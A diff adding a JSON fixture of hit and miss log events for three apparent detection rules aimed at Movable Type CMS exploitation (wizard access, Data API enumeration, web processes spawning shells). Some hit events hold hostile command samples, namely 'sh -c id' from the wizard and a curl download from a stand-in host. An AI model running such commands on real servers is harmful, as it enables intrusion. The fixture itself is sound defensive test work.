@@ -1,0 +1,42 @@
+{
+  "H1": {
+    "hit": [
+      {"name": "POST to the wizard is answered", "events": [
+        {"_index": "logs-apache.access-*", "host.name": "cms01", "source.ip": "203.0.113.40", "http.request.method": "POST", "http.response.status_code": 200, "url.path": "/cgi-bin/mt/mt-wizard.cgi"}]},
+      {"name": "probe for a removed wizard", "events": [
+        {"_index": "logs-nginx.access-*", "host.name": "cms01", "source.ip": "203.0.113.40", "http.request.method": "GET", "http.response.status_code": 404, "url.path": "/mt/mt-wizard.cgi"}]}
+    ],
+    "miss": [
+      {"name": "admin panel and public pages", "events": [
+        {"_index": "logs-apache.access-*", "host.name": "cms01", "source.ip": "10.0.0.9", "http.request.method": "POST", "http.response.status_code": 200, "url.path": "/cgi-bin/mt/mt.cgi"},
+        {"_index": "logs-apache.access-*", "host.name": "cms01", "source.ip": "203.0.113.41", "http.request.method": "GET", "http.response.status_code": 200, "url.path": "/blog/2026/12/post.html"},
+        {"_index": "logs-apache.access-*", "host.name": "cms01", "source.ip": "203.0.113.41", "http.request.method": "GET", "http.response.status_code": 200, "url.path": "/cgi-bin/mt/mt-search.cgi"}]}
+    ]
+  },
+  "H2": {
+    "hit": [
+      {"name": "one address walks list endpoints with many filters", "events": [
+        {"_index": "logs-apache.access-*", "_repeat": 30, "host.name": "cms01", "source.ip": "203.0.113.40", "http.request.method": "GET", "http.response.status_code": 200, "url.path": "/cgi-bin/mt/mt-data-api.cgi/v7/sites/1/entries", "url.query": "search=a{n}&searchFields=keywords"}]}
+    ],
+    "miss": [
+      {"name": "a site widget repeats the same request", "esql_only": true, "events": [
+        {"_index": "logs-apache.access-*", "_repeat": 30, "host.name": "cms01", "source.ip": "203.0.113.41", "http.request.method": "GET", "http.response.status_code": 200, "url.path": "/cgi-bin/mt/mt-data-api.cgi/v7/sites/1/entries", "url.query": "limit=5"}]},
+      {"name": "no Data API traffic", "events": [
+        {"_index": "logs-apache.access-*", "host.name": "cms01", "source.ip": "203.0.113.41", "http.request.method": "GET", "http.response.status_code": 200, "url.path": "/blog/index.html"}]}
+    ]
+  },
+  "H3": {
+    "hit": [
+      {"name": "wizard starts a shell", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "cms01", "user.name": "www-data", "process.parent.name": "perl", "process.parent.command_line": "/usr/bin/perl -w /var/www/cgi-bin/mt/mt-wizard.cgi", "process.name": "sh", "process.command_line": "sh -c id"}]},
+      {"name": "Data API script starts a download", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "cms01", "user.name": "www-data", "process.parent.name": "mt-data-api.cgi", "process.parent.command_line": "mt-data-api.cgi", "process.name": "curl", "process.command_line": "curl -o /tmp/a http://files.test/a"}]}
+    ],
+    "miss": [
+      {"name": "mail and image tools, and a shell from cron", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "cms01", "user.name": "www-data", "process.parent.name": "perl", "process.parent.command_line": "/usr/bin/perl -w /var/www/cgi-bin/mt/mt.cgi", "process.name": "sendmail", "process.command_line": "sendmail -t -oi"},
+        {"_index": "logs-endpoint.events.process-*", "host.name": "cms01", "user.name": "www-data", "process.parent.name": "perl", "process.parent.command_line": "/usr/bin/perl -w /var/www/cgi-bin/mt/mt.cgi", "process.name": "convert", "process.command_line": "convert in.jpg -resize 200 out.jpg"},
+        {"_index": "logs-endpoint.events.process-*", "host.name": "cms01", "user.name": "www-data", "process.parent.name": "cron", "process.parent.command_line": "/usr/sbin/cron -f", "process.name": "sh", "process.command_line": "sh -c /var/www/cgi-bin/mt/tools/run-periodic-tasks"}]}
+    ]
+  }
+}
